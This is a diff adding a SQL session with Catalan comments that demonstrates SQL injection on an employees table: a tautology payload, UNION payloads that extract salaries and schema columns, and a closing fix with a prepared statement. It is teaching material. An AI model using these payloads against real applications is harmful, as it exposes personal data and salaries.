@@ -1,0 +1,56 @@
+-- Una aplicació munta la consulta enganxant el que escriu l'usuari. Ha escrit: joan.serra
+admin@empresa> SELECT nom, usuari FROM empleats WHERE usuari = 'joan.serra';
+    nom     |   usuari   
+------------+------------
+ Joan Serra | joan.serra
+(1 row)
+
+-- Ara escriu:  ' OR '1'='1
+admin@empresa> SELECT nom, usuari FROM empleats WHERE usuari = '' OR '1'='1';
+     nom      |    usuari    
+--------------+--------------
+ Marta Roca   | marta.roca
+ Anna Puig    | anna.puig
+ Joan Serra   | joan.serra
+ Pere Vila    | pere.vila
+ Núria Sala   | nuria.sala
+ Lluís Gil    | lluis.gil
+ Aisha Benali | aisha.benali
+ Oriol Mas    | oriol.mas
+ Clara Font   | clara.font
+ Iker Soto    | iker.soto
+(10 rows)
+
+-- Surten tots. I amb UNION s'hi afegeix una altra consulta: els sous. El -- anul·la la resta
+admin@empresa> SELECT nom, usuari FROM empleats WHERE usuari = '' UNION SELECT nom, CAST(sou AS CHAR(10)) FROM empleats WHERE sou > 3000 -- '
+     > ;
+    nom     | usuari  
+------------+---------
+ Marta Roca | 4200.00
+ Anna Puig  | 3100.00
+(2 rows)
+
+-- O l'esquema sencer de la base, per saber què més hi ha
+admin@empresa> SELECT nom, usuari FROM empleats WHERE usuari = '' UNION SELECT table_name, column_name FROM information_schema.columns WHERE table_name = 'equips' -- '
+     > ;
+  nom   |   usuari   
+--------+------------
+ equips | empleat_id
+ equips | id
+ equips | nom
+ equips | tipus
+(4 rows)
+
+-- La solució: una consulta preparada. El text viatja a part i mai no és SQL
+admin@empresa> PREPARE busca (text) AS SELECT nom, usuari FROM empleats WHERE usuari = $1;
+admin@empresa> EXECUTE busca ('joan.serra');
+    nom     |   usuari   
+------------+------------
+ Joan Serra | joan.serra
+(1 row)
+admin@empresa> EXECUTE busca (''' OR ''1''=''1');
+ nom | usuari 
+-----+--------
+(0 rows)
+
+-- Cap fila: ha buscat un usuari que es digués, literalment,  ' OR '1'='1
